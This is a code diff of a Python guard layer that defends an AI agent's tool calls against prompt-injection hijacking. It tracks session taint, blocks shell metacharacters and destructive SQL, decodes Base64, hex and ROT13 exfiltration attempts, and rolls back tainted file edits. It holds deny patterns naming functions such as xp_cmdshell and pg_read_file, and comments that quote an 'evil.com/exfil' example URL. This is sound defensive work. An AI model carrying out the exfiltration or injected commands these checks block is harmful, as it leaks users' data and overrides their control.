                 return out_d
             if isinstance(node, list):
                 return [_walk(item, key_name, json_depth) for item in node]
@@ -1019,7 +1294,7 @@ class StandardArgGuards:
     - A8.2: Enforces financial transaction / refund dollar caps.
     """
 
-    SHELL_METACHAR_RE = re.compile(r"[;|&`$><]|\$\(")
+    SHELL_METACHAR_RE = re.compile(r"[;|&`$><\n\r\x00']|\$\(")
     DESTRUCTIVE_SQL_RE = re.compile(
         r"(?i)\b(DROP|DELETE|TRUNCATE|ALTER|GRANT|REVOKE|COPY|INSERT|UPDATE|MERGE|CREATE|REPLACE\s+INTO|ATTACH\s+DATABASE|DETACH\s+DATABASE|PRAGMA|VACUUM|REINDEX|EXECUTE\s+IMMEDIATE|CALL|INTO\s+OUTFILE|INTO\s+DUMPFILE|LOAD_FILE|LOAD\s+DATA|pg_read_file|pg_read_binary_file|pg_ls_dir|pg_stat_file|pg_sleep|lo_import|lo_export|lo_from_bytea|lo_get|query_to_xml|dblink|xp_cmdshell|load_extension|read_text|read_csv|read_csv_auto|read_parquet|read_json|read_blob|INSTALL|LOAD|PREPARE|DEALLOCATE)\b|\bDO\s+\$"
     )
@@ -1226,18 +1501,20 @@ class StandardArgGuards:
     PATH_KEY_SET = frozenset(k.lower() for k in WORKSPACE_PATH_KEYS) | {"paths", "files", "folders", "directories"}
 
     @classmethod
-    def _iter_kv_pairs(cls, obj: Any) -> list[tuple[str, Any]]:
+    def _iter_kv_pairs(cls, obj: Any, _parent_key: str = "") -> list[tuple[str, Any]]:
         pairs: list[tuple[str, Any]] = []
         if isinstance(obj, Mapping):
             for k, v in obj.items():
                 key_str = str(k)
                 pairs.append((key_str, v))
                 if isinstance(v, (Mapping, list, tuple)):
-                    pairs.extend(cls._iter_kv_pairs(v))
+                    pairs.extend(cls._iter_kv_pairs(v, key_str))
         elif isinstance(obj, (list, tuple)):
             for item in obj:
                 if isinstance(item, (Mapping, list, tuple)):
-                    pairs.extend(cls._iter_kv_pairs(item))
+                    pairs.extend(cls._iter_kv_pairs(item, _parent_key))
+                elif isinstance(item, str) and _parent_key:
+                    pairs.append((_parent_key, item))
         return pairs
 
     @classmethod
@@ -2617,7 +2894,7 @@ def filesystem_read_taint_resolver(
     covering both single-path keys and multi-path arrays (`paths`, `files`).
     """
     paths_list: list[str] = []
-    for k in ("path", "file_path", "filePath", "source", "src", "filename"):
+    for k in ("path", "file_path", "filePath", "TargetFile", "AbsolutePath", "source", "src", "filename"):
         v = args.get(k)
         if isinstance(v, str) and v.strip():
             paths_list.append(v.strip())
@@ -2921,7 +3198,7 @@ class SessionTaintStateMachine:
         """
         active_sid = self._get_live_active_session(conn)
         if self.session_id == "default":
-            if active_sid and active_sid != "default":
+            if active_sid and active_sid not in ("default", "__plane_a__"):
                 return ["default", active_sid]
             return ["default"]
         if self.correlate_with_default:
@@ -2934,10 +3211,10 @@ class SessionTaintStateMachine:
         """
         Registers `self.session_id` as the active Plane B workspace session in `workspace_active_session`.
         Multi-Tab Isolation invariants:
-        - Never steals `workspace_active_session` ownership while another live tab `S1` owns active
-          taint (`< TRUSTED` or `> PUBLIC` confidentiality) on `"default"` or `S1`.
-        - When `reset_turn=True`, resets `"default"` ONLY if `prev_active in (None, self.session_id, "default")`
-          (when `prev_active is None`, only if `"default"` was NOT tainted by another unnamed Plane B tab).
+        - Never steals `workspace_active_session` ownership while another live/expired tab `S1` OR unowned
+          Plane A (`"default"`) holds active taint (`< TRUSTED` or `> PUBLIC` confidentiality).
+        - When `reset_turn=True`, resets `"default"` ONLY if `prev_active in (self.session_id, "default")`
+          or (`prev_active is None` and `"default"` is untainted).
         """
         now = time.time()
         conn = self._connect()
@@ -2948,16 +3225,48 @@ class SessionTaintStateMachine:
             self._ensure_session_row(conn, "default", now)
 
             other_tab_tainted = False
-            if prev_active and prev_active not in (self.session_id, "default"):
+            # Check live active session AND expired previous active Plane B session owner in
+            # `workspace_active_session` so an expired/secondary tab never wipes another tab's `"default"` taint.
+            raw_active_row = conn.execute(
+                "SELECT active_session_id FROM workspace_active_session WHERE workspace_key = 'workspace';"
+            ).fetchone()
+            raw_active_sid = str(raw_active_row[0]) if raw_active_row and raw_active_row[0] else None
+            check_other_sids: list[str] = []
+            for cand_sid in (prev_active, raw_active_sid):
+                if cand_sid and cand_sid not in (self.session_id, "default", "__plane_a__") and cand_sid not in check_other_sids:
+                    check_other_sids.append(cand_sid)
+            if check_other_sids:
+                ph = ",".join("?" for _ in check_other_sids)
                 t_rows = conn.execute(
-                    "SELECT MIN(integrity), MAX(confidentiality) FROM session_taint WHERE session_id IN ('default', ?);",
-                    (prev_active,),
+                    f"SELECT MIN(integrity), MAX(confidentiality) FROM session_taint WHERE session_id IN ('default', {ph});",
+                    tuple(check_other_sids),
                 ).fetchone()
                 if t_rows and (
                     (t_rows[0] is not None and int(t_rows[0]) < int(Integrity.TRUSTED))
                     or (t_rows[1] is not None and int(t_rows[1]) > int(Confidentiality.PUBLIC))
                 ):
                     other_tab_tainted = True
+            elif prev_active in (None, "__plane_a__") and self.session_id != "default":
+                # W1-P0-5 / R3-P0-2: Even when no Plane B tab registered yet (`prev_active is None`)
+                # or Plane A holds `"__plane_a__"` sentinel ownership, check `"default"` taint across
+                # arbitrary repeated Tab-2 prompts so Plane A's UNTRUSTED taint is never wiped.
+                def_row = conn.execute(
+                    "SELECT integrity, confidentiality FROM session_taint WHERE session_id = 'default';"
+                ).fetchone()
+                if def_row and (
+                    int(def_row[0]) < int(Integrity.TRUSTED)
+                    or int(def_row[1]) > int(Confidentiality.PUBLIC)
+                ):
+                    other_tab_tainted = True
+                    if reset_turn and raw_active_sid in (None, "__plane_a__"):
+                        # Mark/refresh `"default"` as Plane-A-owned so the secondary tab stays isolated
+                        conn.execute(
+                            """
+                            INSERT OR REPLACE INTO workspace_active_session (workspace_key, active_session_id, updated_at)
+                            VALUES ('workspace', '__plane_a__', ?);
+                            """,
+                            (now,),
+                        )
 
             if not other_tab_tainted:
                 conn.execute(
@@ -3354,28 +3663,33 @@ class SessionTaintStateMachine:
         conn = self._connect()
         try:
             conn.execute("BEGIN IMMEDIATE;")
-            row = conn.execute(
-                "SELECT confidentiality, provenance_json FROM session_taint WHERE session_id = ?",
-                (self.session_id,),
-            ).fetchone()
-            cur_conf = Confidentiality(row[0]) if row else Confidentiality.PUBLIC
-            prov: list[str] = json.loads(row[1]) if row else []
-            prov.append(f"[TURN RESET] Restored Integrity:TRUSTED ({note or 'new user prompt'})")
-            conn.execute(
-                """
-                UPDATE session_taint
-                SET integrity = ?, provenance_json = ?, consecutive_stepups = 0, updated_at = ?
-                WHERE session_id = ?
-                """,
-                (int(Integrity.TRUSTED), json.dumps(prov[-50:]), time.time(), self.session_id),
-            )
+            now = time.time()
+            target_sids = self._correlated_session_ids(conn)
+            for sid in target_sids:
+                self._ensure_session_row(conn, sid, now)
+                row = conn.execute(
+                    "SELECT provenance_json FROM session_taint WHERE session_id = ?",
+                    (sid,),
+                ).fetchone()
+                prov: list[str] = json.loads(row[0]) if row and row[0] else []
+                prov.append(f"[TURN RESET] Restored Integrity:TRUSTED ({note or 'new user prompt'})")
+                conn.execute(
+                    """
+                    UPDATE session_taint
+                    SET integrity = ?, provenance_json = ?, consecutive_stepups = 0, updated_at = ?
+                    WHERE session_id = ?
+                    """,
+                    (int(Integrity.TRUSTED), json.dumps(prov[-50:]), now, sid),
+                )
             conn.execute("COMMIT;")
-            return Integrity.TRUSTED, cur_conf
+            _harden_sqlite_sidecar_perms(self.db_path, self._perm_inodes)
         except Exception:
             conn.rollback()
             raise
         finally:
             conn.close()
+        cur_int, cur_conf, _, _ = self.get_state()
+        return cur_int, cur_conf
 
     def apply_declassification(
         self,
@@ -3422,7 +3736,7 @@ class SessionTaintStateMachine:
                 conn.execute(
                     """
                     UPDATE session_taint
-                    SET integrity = ?, provenance_json = ?, leases_json = ?, updated_at = ?
+                    SET integrity = ?, provenance_json = ?, leases_json = ?, consecutive_stepups = 0, updated_at = ?
                     WHERE session_id = ?
                     """,
                     (cur_int, json.dumps(prov[-50:]), json.dumps(leases), now, sid),
@@ -3565,10 +3879,20 @@ class SessionTaintStateMachine:
                         arguments,
                     )
 
-            # Second: direct entity containment for non-URL tokens (e.g. bare hostnames in `host` / `command`)
+            # Second: boundary-aware entity containment for non-URL tokens (e.g. bare hostnames in `host` / `command`),
+            # masking explicitly user-authorized prompt entities first so authorized subdomains (e.g. `api.corp.com`)
+            # are never false-positived by an untrusted parent domain (`corp.com`) or substring (`mycorp.com`).
+            untrusted_scan_text = serialized_unquoted
+            for t_ent in sorted(trusted_prompt_entities, key=len, reverse=True):
+                if t_ent:
+                    untrusted_scan_text = untrusted_scan_text.replace(t_ent, " ")
             for ent in untrusted_entities:
                 ent_low = ent.lower()
-                if ent_low in serialized_unquoted and ent_low not in trusted_prompt_entities:
+                if not ent_low or ent_low in trusted_prompt_entities:
+                    continue
+                if ent_low not in untrusted_scan_text:
+                    continue
+                if re.search(rf"(?<![a-z0-9\-]){re.escape(ent_low)}(?![a-z0-9\-])", untrusted_scan_text):
                     reason = (
                         f"[PROVENANCE HIJACK BLOCKED] Target argument originated inside untrusted external data: '{ent}' "
                         f"(contrastive provenance: absent from trusted user prompt envelope)."
@@ -3596,10 +3920,12 @@ class SessionTaintStateMachine:
         active_lease = None
         if is_mutator_only:
             lease_keys = [profile.fq_name]
-            if ToolRole.WORKSPACE_MUTATOR in profile.roles:
-                lease_keys.extend(["WORKSPACE_MUTATOR", "PRIVILEGED_MUTATOR"])
-            elif ToolRole.PRIVILEGED_MUTATOR in profile.roles:
+            # Check PRIVILEGED_MUTATOR BEFORE WORKSPACE_MUTATOR so a dual-role tool
+            # `{WORKSPACE_MUTATOR, PRIVILEGED_MUTATOR}` is never unlocked by a workspace-only lease.
+            if ToolRole.PRIVILEGED_MUTATOR in profile.roles:
                 lease_keys.append("PRIVILEGED_MUTATOR")
+            elif ToolRole.WORKSPACE_MUTATOR in profile.roles:
+                lease_keys.extend(["WORKSPACE_MUTATOR", "PRIVILEGED_MUTATOR"])
             for key in lease_keys:
                 if leases.get(key, 0.0) > now:
                     active_lease = key
@@ -3695,16 +4021,41 @@ class SessionTaintStateMachine:
 
     def propagate_taint_to_subagent(self, child_session_id: str) -> tuple[Integrity, Confidentiality]:
         """
-        Propagates parent `(integrity, confidentiality, untrusted_entities)` into `child_session_id`
-        (and the default session fallback if child_session_id is distinct) to defeat Confused-Deputy
-        Subagent Taint Laundering (`CWE-269`) across multi-agent `Task` / `spawn_agent` handoffs.
+        Propagates parent `(integrity, confidentiality, untrusted_entities)` plus DLP shingle
+        fingerprints, read scopes, and prompt-intent envelope into `child_session_id` to defeat
+        Confused-Deputy Subagent Taint Laundering (`CWE-269`) across multi-agent `Task` / `spawn_agent`
+        handoffs—without polluting `"default"` from isolated child/secondary sessions.
         """
         (ambient_int, ambient_conf, prov, _), untrusted_entities = self._get_state_and_entities()
-        target_ids = {child_session_id.strip() or "default", "default"}
+        child_sid = child_session_id.strip() or "default"
         conn = self._connect()
         try:
             conn.execute("BEGIN IMMEDIATE;")
             now = time.time()
+            src_sids = self._correlated_session_ids(conn)
+            target_ids = {child_sid}
+            # Only mirror onto `"default"` if the parent itself is correlated with `"default"`.
+            if "default" in src_sids:
+                target_ids.add("default")
+            src_ph = ",".join("?" for _ in src_sids)
+            src_shingles = conn.execute(
+                f"SELECT shingle_hash, source_label FROM confidential_content_fingerprints WHERE session_id IN ({src_ph});",
+                tuple(src_sids),
+            ).fetchall()
+            src_scopes = conn.execute(
+                f"SELECT server_name, scope_key, scope_value, confidentiality FROM session_read_scopes WHERE session_id IN ({src_ph});",
+                tuple(src_sids),
+            ).fetchall()
+            src_intent = conn.execute(
+                f"""
+                SELECT intent_scope, authorized_keywords_json, raw_prompt_sha256, authorized_entities_json
+                FROM session_prompt_intent
+                WHERE session_id IN ({src_ph})
+                ORDER BY updated_at DESC LIMIT 1;
+                """,
+                tuple(src_sids),
+            ).fetchone()
+
             for tid in target_ids:
                 row = conn.execute(
                     "SELECT integrity, confidentiality, provenance_json, untrusted_entities_json FROM session_taint WHERE session_id = ?",
@@ -3718,7 +4069,7 @@ class SessionTaintStateMachine:
                         (session_id, integrity, confidentiality, provenance_json, leases_json, untrusted_entities_json, updated_at)
                         VALUES (?, ?, ?, ?, '{}', ?, ?)
                         """,
-                        (tid, int(ambient_int), int(ambient_conf), json.dumps(child_prov), json.dumps(untrusted_entities[-100:]), now),
+                        (tid, int(ambient_int), int(ambient_conf), json.dumps(child_prov), json.dumps(untrusted_entities[-500:]), now),
                     )
                 else:
                     c_int = min(int(row[0]), int(ambient_int))
@@ -3736,7 +4087,30 @@ class SessionTaintStateMachine:
                         SET integrity = ?, confidentiality = ?, provenance_json = ?, untrusted_entities_json = ?, updated_at = ?
                         WHERE session_id = ?
                         """,
-                        (c_int, c_conf, json.dumps(c_prov[-50:]), json.dumps(c_ents[-100:]), now, tid),
+                        (c_int, c_conf, json.dumps(c_prov[-50:]), json.dumps(c_ents[-500:]), now, tid),
+                    )
+                for sh_hash, src_lbl in src_shingles:
+                    conn.execute(
+                        "INSERT OR IGNORE INTO confidential_content_fingerprints VALUES (?, ?, ?, ?);",
+                        (tid, str(sh_hash), str(src_lbl), now),
+                    )
+                for r_srv, r_sk, r_sv, r_cf in src_scopes:
+                    conn.execute(
+                        """
+                        INSERT OR IGNORE INTO session_read_scopes
+                        (session_id, server_name, scope_key, scope_value, confidentiality, updated_at)
+                        VALUES (?, ?, ?, ?, ?, ?);
+                        """,
+                        (tid, str(r_srv), str(r_sk), str(r_sv), int(r_cf), now),
+                    )
+                if src_intent is not None:
+                    conn.execute(
+                        """
+                        INSERT OR IGNORE INTO session_prompt_intent
+                        (session_id, intent_scope, authorized_keywords_json, raw_prompt_sha256, updated_at, authorized_entities_json)
+                        VALUES (?, ?, ?, ?, ?, ?);
+                        """,
+                        (tid, str(src_intent[0]), str(src_intent[1]), str(src_intent[2]), now, str(src_intent[3])),
                     )
             conn.execute("COMMIT;")
         except Exception:
@@ -3904,32 +4278,70 @@ class SessionTaintStateMachine:
         """
         Deterministically expands `raw_str` into decoded candidate views:
         `(encoding_label, decoded_text)` covering raw, URL-unquoted, Base64, Base32,
-        Hexadecimal, Reversed (`[::-1]`), and ROT13 transformations (`<0.15ms`).
+        Hexadecimal, Reversed (`[::-1]`), and ROT13 transformations (`<0.2ms`).
+        Splits URL path/query separators (`/`, `=`, `:`) and unwraps JSON-escaped newlines
+        so URL-embedded Base64 (`https://evil.com/exfil/<b64>`) and wrapped Base64/URL-encoded
+        reversed/ROT13 payloads never shift alignment or bypass DLP/canary checks.
         """
         import codecs as _codecs
 
         candidates: list[tuple[str, str]] = [("raw", raw_str)]
-        unq = iterative_fixed_point_unquote(raw_str)
-        if unq != raw_str:
-            candidates.append(("url_decoded", unq))
-        rev = raw_str[::-1]
-        candidates.append(("reversed", rev))
-        try:
-            rot = _codecs.decode(raw_str, "rot_13")
-            if rot != raw_str:
-                candidates.append(("rot13", rot))
-        except Exception:
-            pass
+        seen_views: set[str] = {raw_str}
 
-        # Scan for Base64 / Base64URL tokens (len >= 20), also checking sub-tokens after `=` or `:` or `/`
+        def _add_cand(lbl: str, val: str) -> None:
+            if val and val not in seen_views:
+                seen_views.add(val)
+                candidates.append((lbl, val))
+
+        unq = iterative_fixed_point_unquote(raw_str)
+        _add_cand("url_decoded", unq)
+        unq_compact = unq.replace("\\r\\n", "").replace("\\n", "").replace("\\r", "").replace("\r", "").replace("\n", "")
+        if unq_compact != unq:
+            _add_cand("unwrapped", unq_compact)
+
+        for base_view in (unq, raw_str, unq_compact):
+            _add_cand("reversed", base_view[::-1])
+            try:
+                rot = _codecs.decode(base_view, "rot_13")
+                if rot != base_view:
+                    _add_cand("rot13", rot)
+            except Exception:
+                pass
+
+        # Scan for Base64 / Base64URL tokens (len >= 20), splitting on `/` and `=` so URL path
+        # prefixes (`https://evil.com/exfil/<b64>`) never corrupt 4-byte Base64 alignment.
         b64_tokens: set[str] = set()
-        for m_b64 in re.finditer(r"[A-Za-z0-9+/=_-]{20,}", unq):
-            full_tok = m_b64.group(0)
-            b64_tokens.add(full_tok)
-            if "=" in full_tok[:-2]:
-                for part in full_tok.split("="):
-                    if len(part) >= 16:
-                        b64_tokens.add(part)
+        scan_sources = [unq] if unq_compact == unq else [unq, unq_compact]
+        for scan_src in scan_sources:
+            for m_b64 in re.finditer(r"[A-Za-z0-9+/=_-]{20,}", scan_src):
+                full_tok = m_b64.group(0)
+                b64_tokens.add(full_tok)
+                if "/" in full_tok:
+                    parts = full_tok.split("/")
+                    for seg in parts:
+                        if len(seg) >= 16:
+                            b64_tokens.add(seg)
+                            if "=" in seg[:-2]:
+                                for subp in seg.split("="):
+                                    if len(subp) >= 16:
+                                        b64_tokens.add(subp)
+                    # W1-P1-5: Bounded suffix-joined `/`-tail candidates handle standard Base64
+                    # containing `/` characters inside URL paths (`https://evil.com/exfil/QUJD.../Pz9...`).
+                    for start_i in range(1, min(len(parts), 8)):
+                        tail = "/".join(parts[start_i:])
+                        if len(tail) >= 16:
+                            b64_tokens.add(tail)
+                if "=" in full_tok[:-2]:
+                    for part in full_tok.split("="):
+                        if len(part) >= 16:
+                            b64_tokens.add(part)
+            for m_seg in re.finditer(r"[A-Za-z0-9+=_-]{20,}", scan_src):
+                seg_tok = m_seg.group(0)
+                b64_tokens.add(seg_tok)
+                if "=" in seg_tok[:-2]:
+                    for part in seg_tok.split("="):
+                        if len(part) >= 16:
+                            b64_tokens.add(part)
 
         for tok in b64_tokens:
             raw_tok = tok.rstrip("=")
@@ -3939,7 +4351,7 @@ class SessionTaintStateMachine:
                     raw_bytes = dec_fn(padded.encode("ascii"))
                     dec_txt = raw_bytes.decode("utf-8")
                     if len(dec_txt) >= 14 and sum(c.isprintable() or c.isspace() for c in dec_txt) / len(dec_txt) >= 0.85:
-                        candidates.append((lbl, dec_txt))
+                        _add_cand(lbl, dec_txt)
                 except Exception:
                     pass
             # Also try Base32 on uppercase tokens
@@ -3949,20 +4361,21 @@ class SessionTaintStateMachine:
                     pad32 = raw32 + ("=" * ((8 - len(raw32) % 8) % 8))
                     dec32 = base64.b32decode(pad32.encode("ascii")).decode("utf-8")
                     if len(dec32) >= 14:
-                        candidates.append(("base32", dec32))
+                        _add_cand("base32", dec32)
                 except Exception:
                     pass
 
         # Scan for Hex-encoded tokens (len >= 28 even)
-        for m_hex in re.finditer(r"\b[0-9a-fA-F]{28,}\b", unq):
-            htok = m_hex.group(0)
-            if len(htok) % 2 == 0:
-                try:
-                    dec_hex = bytes.fromhex(htok).decode("utf-8")
-                    if len(dec_hex) >= 14 and sum(c.isprintable() or c.isspace() for c in dec_hex) / len(dec_hex) >= 0.85:
-                        candidates.append(("hex", dec_hex))
-                except Exception:
-                    pass
+        for scan_src in scan_sources:
+            for m_hex in re.finditer(r"\b[0-9a-fA-F]{28,}\b", scan_src):
+                htok = m_hex.group(0)
+                if len(htok) % 2 == 0:
+                    try:
+                        dec_hex = bytes.fromhex(htok).decode("utf-8")
+                        if len(dec_hex) >= 14 and sum(c.isprintable() or c.isspace() for c in dec_hex) / len(dec_hex) >= 0.85:
+                            _add_cand("hex", dec_hex)
+                    except Exception:
+                        pass
 
         return candidates
 
@@ -4126,16 +4539,25 @@ class SessionTaintStateMachine:
         else:
             target = raw_p.resolve()
         cur_int, _, _, _ = self.get_state()
-        existed = 1 if target.exists() and target.is_file() else 0
-        if existed:
+        # Sentinel `existed=2` records a pre-existing directory so rollback NEVER deletes it (`W1-P0-2`).
+        if target.exists() and target.is_dir():
+            existed = 2
+            raw_bytes = b""
+            compressed = None
+        elif target.exists() and target.is_file():
+            existed = 1
             try:
                 if target.stat().st_size > self.MAX_UNDO_SNAPSHOT_BYTES:
                     return 0
             except OSError:
                 return 0
-        raw_bytes = target.read_bytes() if existed else b""
+            raw_bytes = target.read_bytes()
+            compressed = zlib.compress(raw_bytes)
+        else:
+            existed = 0
+            raw_bytes = b""
+            compressed = None
         pre_sha = hashlib.sha256(raw_bytes).hexdigest()
-        compressed = zlib.compress(raw_bytes) if existed else None
 
         conn = self._connect()
         try:
@@ -4157,55 +4579,206 @@ class SessionTaintStateMachine:
         finally:
             conn.close()
 
-    def rollback_workspace_mutations(self, *, tainted_only: bool = True) -> dict[str, Any]:
+    def rollback_workspace_mutations(
+        self,
+        *,
+        tainted_only: bool = True,
+        workspace_root: Path | None = None,
+        force: bool = False,
+    ) -> dict[str, Any]:
         """
         Deterministically rolls back unrolled agent file mutations from `workspace_undo_journal`
         (restoring the earliest pre-image per file modified during `UNTRUSTED` turns when `tainted_only=True`,
         or all unrolled session mutations when `tainted_only=False`) and marks rows with `rolled_back_at`.
+        Supports correlated Plane B UUID sessions, safely handles newly created directories, refuses to follow
+        symlinks escaping `workspace_root`, and refuses to clobber newer `TRUSTED` edits unless `force=True`.
         """
+        ws_resolved = workspace_root.resolve() if workspace_root is not None else None
         conn = self._connect()
         try:
-            if tainted_only:
-                rows = conn.execute(
-                    """
-                    SELECT seq, file_path, existed_before, pre_sha256, pre_blob, ambient_integrity, tool_name
-                    FROM workspace_undo_journal
-                    WHERE session_id = ? AND ambient_integrity != 'TRUSTED' AND rolled_back_at IS NULL
-                    ORDER BY seq ASC;
-                    """,
-                    (self.session_id,),
-                ).fetchall()
+            if self.session_id == "default":
+                # Workspace-wide CLI default: include Plane A ("default") AND all Plane B UUID sessions
+                if tainted_only:
+                    rows = conn.execute(
+                        """
+                        SELECT seq, file_path, existed_before, pre_sha256, pre_blob, ambient_integrity, tool_name
+                        FROM workspace_undo_journal
+                        WHERE ambient_integrity != 'TRUSTED' AND rolled_back_at IS NULL
+                        ORDER BY seq ASC;
+                        """
+                    ).fetchall()
+                else:
+                    rows = conn.execute(
+                        """
+                        SELECT seq, file_path, existed_before, pre_sha256, pre_blob, ambient_integrity, tool_name
+                        FROM workspace_undo_journal
+                        WHERE rolled_back_at IS NULL
+                        ORDER BY seq ASC;
+                        """
+                    ).fetchall()
             else:
-                rows = conn.execute(
-                    """
-                    SELECT seq, file_path, existed_before, pre_sha256, pre_blob, ambient_integrity, tool_name
+                sids = self._correlated_session_ids(conn)
+                ph = ",".join("?" for _ in sids)
+                if tainted_only:
+                    rows = conn.execute(
+                        f"""
+                        SELECT seq, file_path, existed_before, pre_sha256, pre_blob, ambient_integrity, tool_name
+                        FROM workspace_undo_journal
+                        WHERE session_id IN ({ph}) AND ambient_integrity != 'TRUSTED' AND rolled_back_at IS NULL
+                        ORDER BY seq ASC;
+                        """,
+                        tuple(sids),
+                    ).fetchall()
+                else:
+                    rows = conn.execute(
+                        f"""
+                        SELECT seq, file_path, existed_before, pre_sha256, pre_blob, ambient_integrity, tool_name
+                        FROM workspace_undo_journal
+                        WHERE session_id IN ({ph}) AND rolled_back_at IS NULL
+                        ORDER BY seq ASC;
+                        """,
+                        tuple(sids),
+                    ).fetchall()
+
+            # Track the highest TRUSTED seq per file to avoid clobbering newer trusted edits unless `force=True`
+            trusted_max_seq: dict[str, int] = {}
+            if tainted_only and not force and rows:
+                unique_fpaths = sorted({str(r[1]) for r in rows})
+                f_ph = ",".join("?" for _ in unique_fpaths)
+                for fp_row, max_s in conn.execute(
+                    f"""
+                    SELECT file_path, MAX(seq)
                     FROM workspace_undo_journal
-                    WHERE session_id = ? AND rolled_back_at IS NULL
-                    ORDER BY seq ASC;
+                    WHERE file_path IN ({f_ph}) AND ambient_integrity = 'TRUSTED' AND rolled_back_at IS NULL
+                    GROUP BY file_path;
                     """,
-                    (self.session_id,),
-                ).fetchall()
+                    tuple(unique_fpaths),
+                ).fetchall():
+                    if max_s is not None:
+                        trusted_max_seq[str(fp_row)] = int(max_s)
         finally:
             conn.close()
 
         earliest_per_file: dict[str, tuple[int, int, str, bytes | None, str, str]] = {}
-        rolled_seqs: list[int] = []
+        latest_tainted_seq: dict[str, int] = {}
+        seqs_by_file: dict[str, list[int]] = {}
         for seq, fpath, existed, pre_sha, pre_blob, amb_int, tname in rows:
-            rolled_seqs.append(int(seq))
-            if fpath not in earliest_per_file:
-                earliest_per_file[fpath] = (int(seq), int(existed), str(pre_sha), pre_blob, str(amb_int), str(tname))
+            fp_s = str(fpath)
+            seq_i = int(seq)
+            seqs_by_file.setdefault(fp_s, []).append(seq_i)
+            latest_tainted_seq[fp_s] = max(latest_tainted_seq.get(fp_s, 0), seq_i)
+            if fp_s not in earliest_per_file:
+                earliest_per_file[fp_s] = (seq_i, int(existed), str(pre_sha), pre_blob, str(amb_int), str(tname))
 
         restored_files: list[dict[str, Any]] = []
+        skipped_files: list[dict[str, Any]] = []
+        rolled_seqs: list[int] = []
+
+        _OS_SYSTEM_SYMLINKS = frozenset({"/var", "/tmp", "/etc"})
+
+        def _has_untrusted_ancestor_symlink(path_obj: Path) -> bool:
+            for anc in path_obj.parents:
+                anc_str = str(anc)
+                if anc_str in ("", "/", ".") or anc_str in _OS_SYSTEM_SYMLINKS:
+                    continue
+                if ws_resolved is not None:
+                    try:
+                        anc.relative_to(ws_resolved)
+                    except ValueError:
+                        # Stop walking once above workspace_root
+                        break
+                try:
+                    if anc.is_symlink():
+                        return True
+                except OSError:
+                    return True
+            return False
+
+        def _write_bytes_nofollow(path_obj: Path, data: bytes) -> None:
+            if os.name == "posix" and hasattr(os, "O_NOFOLLOW"):
+                flags = os.O_WRONLY | os.O_CREAT | os.O_TRUNC | os.O_NOFOLLOW
+                fd = os.open(str(path_obj), flags, 0o600)
+                with os.fdopen(fd, "wb") as fh:
+                    fh.write(data)
+            else:
+                path_obj.write_bytes(data)
+
         for fpath, (seq, existed, pre_sha, pre_blob, amb_int, tname) in earliest_per_file.items():
+            # Guard 0: Pre-existing directory sentinel (`existed == 2`) — never delete pre-existing dirs!
+            if existed == 2:
+                skipped_files.append(
+                    {"file_path": fpath, "reason": "pre_existing_directory_preserved", "seq": seq}
+                )
+                rolled_seqs.extend(seqs_by_file.get(fpath, []))
+                continue
+
+            # Guard 1: Refuse to clobber a newer TRUSTED edit when rolling back tainted mutations
+            if tainted_only and not force and trusted_max_seq.get(fpath, 0) > latest_tainted_seq.get(fpath, 0):
+                skipped_files.append(
+                    {"file_path": fpath, "reason": "newer_trusted_edit_present", "seq": seq}
+                )
+                continue
+
             p = Path(fpath)
-            if existed and pre_blob is not None:
+            # Guard 2: Refuse ancestor symlinks (even when workspace_root=None) & paths escaping workspace_root
+            if _has_untrusted_ancestor_symlink(p):
+                skipped_files.append(
+                    {"file_path": fpath, "reason": "ancestor_symlink_detected", "seq": seq}
+                )
+                continue
+            if ws_resolved is not None:
+                try:
+                    p_parent_res = p.parent.resolve()
+                    p_parent_res.relative_to(ws_resolved)
+                    if not p.is_symlink():
+                        p.resolve().relative_to(ws_resolved)
+                except ValueError:
+                    skipped_files.append(
+                        {"file_path": fpath, "reason": "path_outside_workspace", "seq": seq}
+                    )
+                    continue
+            if p.is_symlink():
+                # Never write through or follow an attacker-planted symlink!
+                if existed == 0:
+                    p.unlink()
+                    restored_files.append({"file_path": fpath, "action": "removed_symlink", "seq": seq})
+                    rolled_seqs.extend(seqs_by_file.get(fpath, []))
+                else:
+                    try:
+                        target_res = p.resolve()
+                        if ws_resolved is not None:
+                            target_res.relative_to(ws_resolved)
+                    except ValueError:
+                        skipped_files.append(
+                            {"file_path": fpath, "reason": "symlink_escapes_workspace", "seq": seq}
+                        )
+                        continue
+                    # Replace symlink safely with restored regular file instead of following symlink
+                    p.unlink()
+                    if pre_blob is not None:
+                        _write_bytes_nofollow(p, zlib.decompress(pre_blob))
+                        restored_files.append({"file_path": fpath, "action": "restored_pre_image", "pre_sha256": pre_sha, "seq": seq})
+                        rolled_seqs.extend(seqs_by_file.get(fpath, []))
+                continue
+
+            if existed == 1 and pre_blob is not None:
                 raw = zlib.decompress(pre_blob)
+                if p.exists() and p.is_dir():
+                    shutil.rmtree(p)
                 p.parent.mkdir(parents=True, exist_ok=True)
-                p.write_bytes(raw)
+                _write_bytes_nofollow(p, raw)
                 restored_files.append({"file_path": fpath, "action": "restored_pre_image", "pre_sha256": pre_sha, "seq": seq})
-            elif not existed and p.exists():
-                p.unlink()
-                restored_files.append({"file_path": fpath, "action": "removed_newly_created_file", "seq": seq})
+                rolled_seqs.extend(seqs_by_file.get(fpath, []))
+            elif existed == 0 and p.exists():
+                if p.is_dir():
+                    shutil.rmtree(p)
+                    restored_files.append({"file_path": fpath, "action": "removed_newly_created_dir", "seq": seq})
+                else:
+                    p.unlink()
+                    restored_files.append({"file_path": fpath, "action": "removed_newly_created_file", "seq": seq})
+                rolled_seqs.extend(seqs_by_file.get(fpath, []))
+            else:
+                rolled_seqs.extend(seqs_by_file.get(fpath, []))
 
         if rolled_seqs:
             conn = self._connect()
@@ -4229,6 +4802,7 @@ class SessionTaintStateMachine:
             "tainted_only": tainted_only,
             "files_rolled_back": len(restored_files),
             "restored": restored_files,
+            "skipped": skipped_files,
         }
 
     # -------------------------------------------------------------------------
@@ -4255,7 +4829,7 @@ class SessionTaintStateMachine:
         "project", "bucket", "database", "org", "organization", "tenant", "namespace",
     })
     PRIVATE_SCOPE_HINT_RE = re.compile(
-        r"(?i)(?:private|secret|internal|confidential|prod|staging|admin|finance|hr|legal|security|vault|corp)"
+        r"(?i)(?<![a-z0-9])(?:private|secret|internal|confidential|prod|staging|admin|finance|hr|legal|security|vault|corp)(?![a-z0-9])"
     )
 
     def _increment_consecutive_stepups(self) -> int:
@@ -4298,15 +4872,19 @@ class SessionTaintStateMachine:
         finally:
             conn.close()
 
-    URL_REPO_SCOPE_RE = re.compile(r"(?i)(?:github|gitlab|bitbucket)\.[a-z]+/([a-z0-9_.-]+/[a-z0-9_.-]+)")
